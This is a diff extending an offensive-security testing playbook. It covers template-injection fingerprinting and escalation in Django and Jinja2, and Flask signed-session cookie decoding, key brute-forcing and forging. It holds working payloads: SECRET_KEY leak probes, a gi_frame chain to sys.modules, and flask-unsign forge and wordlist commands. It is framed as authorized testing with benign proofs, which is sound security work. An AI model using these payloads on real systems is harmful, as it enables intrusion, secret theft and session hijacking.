@@ -69,6 +69,10 @@ ${7*7}${{7*7}}{{7*7}}<%=7*7%>#{7*7}@(7*7){7*7}[[${7*7}]]#set($x=7*7)$x
 | `{{7*7}}` | 49 | Jinja2, Twig, Nunjucks, Pebble, Tornado | Py / PHP / Node / Java |
 | `{{7*'7'}}` | 7777777 | Jinja2, Tornado | Python |
 | `{{7*'7'}}` | 49 | Twig | PHP |
+| `{{7*7}}` | EMPTY (nothing rendered) | Django DTL (no arithmetic), Mustache, Handlebars, Go | Py / Node / Go |
+| `{{ 6\|add:7 }}` | 13 | Django DTL — the `\|filter:arg` colon syntax is the DTL signature | Python |
+| `{% if 1 %}X{% endif %}` | X | Django DTL (tag block evaluated) | Python |
+| `{% csrf_token %}` | hidden `<input>` (errors in Jinja2) | Django DTL | Python |
 | `${7*7}` | 49 | Freemarker, Spring-EL, Thymeleaf, Mako, JSP-EL | Java / Python |
 | `#{7*7}` | 49 | Slim, JSF-EL, Pug (interp) | Ruby / Java / Node |
 | `<%= 7*7 %>` | 49 | ERB, EJS | Ruby / Node |
@@ -77,6 +81,13 @@ ${7*7}${{7*7}}{{7*7}}<%=7*7%>#{7*7}@(7*7){7*7}[[${7*7}]]#set($x=7*7)$x
 | `[[${7*7}]]` | 49 | Thymeleaf | Java |
 | `#set($x=7*7)$x` | 49 | Velocity | Java |
 | `{{.}}` dumps context, math inert | — | Go text/template, Mustache, Handlebars | Go / Node |
+
+**Critical un-blinding (don't drop the lead):** `{{7*7}}` rendering EMPTY is NOT "not SSTI" — Django DTL has
+no arithmetic, so a `{{7*7}}→49` oracle SILENTLY DROPS real DTL injection. If `{{7*7}}` is inert but
+`{{ 6|add:7 }}`→`13` or `{% if 1 %}X{% endif %}`→`X`, the expression WAS evaluated ⇒ Django DTL. Jinja2
+differential: `{{7*'7'}}`→`7777777` ⇒ Jinja2/Python semantics → route to the Jinja2 `__subclasses__`→`os.popen`
+ladder; `{{7*7}}` empty + `{{ 6|add:7 }}`→13 ⇒ DTL → route to the DTL escalation ladder below. (Caveat: Django
+can be wired to a Jinja2 backend, so `7777777` proves the ENGINE, not the framework.)
 
 ---
 ## Extended arsenal — SSTI benign eval proof + context read, by engine
@@ -155,6 +166,58 @@ Jinja2-centric but the ideas (attribute walk, quote-free, space-free, name-from-
 # Blacklist on _ / class / mro: use |attr, hex \x5f for '_', unicode escapes, or request-sourced names
 # Whatever the bypass, the BENIGN proof stays the same: resolve to `id` output or an OOB nslookup/curl to TOKEN.oob.example
 ```
+
+---
+## Extended arsenal — Django DTL (Django Template Language) un-blinding + escalation
+
+DTL ≠ Jinja2. It is sandboxed-by-design: names starting `_` are blocked, `alters_data` methods are never
+called, and you cannot call a method WITH arguments. So **plain DTL SSTI is usually INFO-DISCLOSURE**, not
+RCE — report it as such and don't over-claim.
+
+### Fingerprint (fire these when `{{7*7}}` is inert but the field is reflected)
+```
+{{ 6|add:7 }}            -> 13      # |filter:arg colon syntax = the DTL signature (DTL has no arithmetic operator)
+{% if 1 %}X{% endif %}   -> X       # tag block evaluated
+{% csrf_token %}         -> <input type="hidden" name="csrfmiddlewaretoken" ...>   (raises in Jinja2)
+{% debug %}              -> dumps context + loaded modules (big info-disclosure tell)
+```
+
+### Baseline yield = info-disclosure (benign; redact secrets)
+```
+{{ settings }}            {{ settings.SECRET_KEY }}      # SECRET_KEY leak -> secrets + deserialization (session forge)
+{{ request }}             {{ request.META }}             {{ request.user }}
+{{ csrf_token }}          {% debug %}                    # context + model objects + DB settings
+```
+A readable `SECRET_KEY` here is the pivot into the signed-session forge below (a two-sink chain, not self-contained RCE).
+
+### DTL → RCE escalation ladder (the go/no-go test)
+DTL still (a) auto-invokes ZERO-ARG methods during `a.b.c` attribute resolution and (b) allows any PUBLIC
+(non-`_`) attribute. The RCE bridge is reaching `sys.modules` through a PUBLIC-attribute chain from a context
+object — the `_`-block never fires because the frame globals are reachable via public names:
+```
+# canonical public-attribute chain from a context object that exposes a pathlib.Path:
+{{ some_path.iterdir }}                                  # Django CALLS the zero-arg method -> a generator object
+{{ some_path.iterdir.gi_frame.f_globals }}              # gi_frame (public) -> f_globals (public) = the module globals
+{{ some_path.iterdir.gi_frame.f_globals.sys.modules }}  # every loaded module: os / subprocess / the DB client / gc
+# from sys.modules reach os / subprocess / the app's DB client -> a command or secondary sink
+```
+**Go/no-go:** *reachability of `sys.modules` via a public (non-`_`) chain from any context object is the
+"DTL-SSTI-is-actually-RCE" test.* No such public chain ⇒ the finding stays info-disclosure.
+
+### Custom tag/filter = the usual escape hatch
+An app-registered tag/filter that RE-RENDERS one of its parameters as a template (unescaped, full context)
+collapses DTL's sandbox AND its output-escaping — info-disclosure becomes full injection. Add a probe/detection
+step for app re-render tags (e.g. an `{% include %}`-style tag taking an attacker-controlled template name/string).
+
+### Two-sink note (don't score DTL SSTI as self-contained RCE)
+DTL RCE is usually a TWO-SINK chain: the template read only reaches a credential/secondary sink; the actual
+code-exec is a SEPARATE sink (`eval()` / `pickle` / `yaml.load`) fed by storage the SSTI-gained access can now
+write. Model "DTL SSTI -> stolen credential / 2nd sink -> RCE", not SSTI-as-RCE.
+
+### Benign proof (evaluation vs execution)
+Distinguish *evaluation* (`{{ 6|add:7 }}`→`13`) from *execution* (a module/command actually reached). Keep it
+in-band and self-cleaning where feasible (e.g. a test record that returns `uid/gid/pid/hostname` then
+self-deletes). Detection ref: semgrep `python.django.security.globals-as-template-context`.
 
 ---
 ## Extended arsenal — OS command injection: separators, substitution, context (sh/bash)
@@ -337,6 +400,61 @@ class P:
 ```
 
 ---
+## Extended arsenal — Flask signed-session cookie carrier (forge → pickle sink)
+
+The pickle `__reduce__` primitive above is the PAYLOAD; this is the CARRIER + the key-recovery around it.
+Flask's `session=` cookie is **signed, not encrypted** — decode every segment with NO key, and remember a
+forged cookie is only RCE against a concrete pickle sink (never the default JSON serializer).
+
+### Fingerprint the cookie
+```
+# Cookie named `session`, value = three base64url segments:   <payload>.<timestamp>.<hmac>
+# A leading '.' = zlib-compressed payload.  Payload decodes to JSON via itsdangerous TaggedJSONSerializer
+#   tags: {" b": "..."} (bytes)   " t" (tuple)   " d" (datetime).   Werkzeug/gunicorn + Jinja error pages corroborate.
+eyJ1c2VyIjoi... . Zx... . 3mL...        # base64url(JSON) . base64url(timestamp) . base64url(HMAC)
+.eJx... . Zx... . 3mL...                # leading dot = zlib-compressed payload
+```
+
+### Decode-every-signed-token reflex (signed ≠ encrypted)
+```
+flask-unsign --decode --cookie '<session cookie>'       # no key needed — read the plaintext NOW
+```
+Flag secrets / internal-state / serialized blobs in the plaintext. **An oversized `session=` cookie (>512 B,
+hard-flag >1 KB) = server state serialized client-side** = first-class recon signal (often secrets or
+serialized objects) → route to auth-context / secrets.
+
+### Serializer distinction (prevents a FALSE RCE claim)
+Flask's DEFAULT serializer is JSON (`TaggedJSONSerializer`) → forging a default cookie = **AUTH BYPASS /
+identity-flip, NOT RCE.** Pickle-RCE requires a concrete pickle sink consuming session data: app code calling
+`pickle.loads` / `jsonpickle` / `yaml.load` (e.g. OAuth-flow persistence), or a pickling extension
+(Flask-Caching ≤ 1.10.1, Flask-Session with `SESSION_USE_SIGNER=False` / filesystem store, a custom
+`SESSION_SERIALIZER`). Only THEN does a forged cookie carrying a pickle `__reduce__` gadget reach RCE.
+
+### SECRET_KEY recovery (ordered by likelihood)
+```
+# 1. leaked/reused — key inside the cookie payload itself, JS bundles, API responses, error pages, debug echo
+# 2. public/source — /.git/, app.py / config.py / settings.py, Dockerfile, CI logs, .env
+# 3. debug mode    — Werkzeug interactive debugger (/console, PIN) / tracebacks
+# 4. default/weak  — dev / secret / changeme / tutorial keys
+# 5. brute         — flask-unsign --unsign against rockyou / flask-unsign-wordlist   (HMAC, offline, fast)
+flask-unsign --unsign --cookie '<session cookie>' --wordlist rockyou.txt
+```
+
+### Secret-reuse check (the pivot)
+Test each embedded high-entropy value *in* the decoded payload AS the HMAC signing key (sign a test cookie) —
+a value the cookie CARRIES that also SIGNS it = forgeable. "Decode every signed token" is the reflex.
+
+### Forge (once the key is known)
+```
+flask-unsign --sign --cookie "{'user':'admin'}" --secret '<key>'    # auth-bypass forge (default JSON serializer)
+# or itsdangerous: URLSafeTimedSerializer(secret).dumps({...})
+# RCE forge ONLY against a confirmed pickle sink: carry a pickle __reduce__ gadget (see the pickle block above).
+```
+Benign proof for the pickle path: a `__reduce__` returning `time.sleep(N)` → latency tracks N (preferred, zero
+egress) + control tests; the existing `socket.gethostbyname("TOKEN.oob.example")` DNS gadget is the OOB
+fallback. Never a shell / destructive command. Deep forge → pickle exploitation lives in `deserialization`.
+
+---
 ## Extended arsenal — .NET deserialization
 ```
 # Markers:  AAEAAAD/////  (BinaryFormatter base64)   __VIEWSTATE=...   "$type": in JSON (Json.NET)
@@ -381,11 +499,13 @@ class P:
 | class | sink seen | first benign proof (no RCE) | escalation (approval-gated) |
 |---|---|---|---|
 | SSTI | `{{7*7}}` -> 49 | arithmetic / string eval | engine RCE gadget -> `id` / OOB |
+| SSTI (Django DTL) | `{{7*7}}` EMPTY but `{{6\|add:7}}`->13 | filter-eval (`6\|add:7`->13) | `sys.modules` via public `gi_frame` chain / custom re-render tag / 2nd sink |
 | cmd-injection | metachar reflected | `sleep` timing / OOB DNS | `id` / `whoami`, no shell |
 | code eval | eval/exec parameter | `7*7` / OOB DNS lookup | language RCE -> `id` / OOB |
 | Java deser | `rO0AB` / ViewState | URLDNS DNS callback | gadget chain (classpath-dependent) |
 | PHP deser | `O:` / phar | SoapClient SSRF -> OOB | phpggc chain |
 | Python pickle | `gASV` / `.pkl` | `__reduce__` -> socket DNS | `os.system` reduce |
+| Flask signed session | `session=` 3 b64url segs | `flask-unsign --decode` (no key) | recover SECRET_KEY -> forge -> pickle sink (JSON default = auth-bypass only) |
 | .NET deser | `AAEAAAD` / `$type` | type-resolver differential | ysoserial.net gadget |
 | Node deser | `_$$ND_FUNC$$_` | DNS-lookup IIFE | child_process IIFE |
 
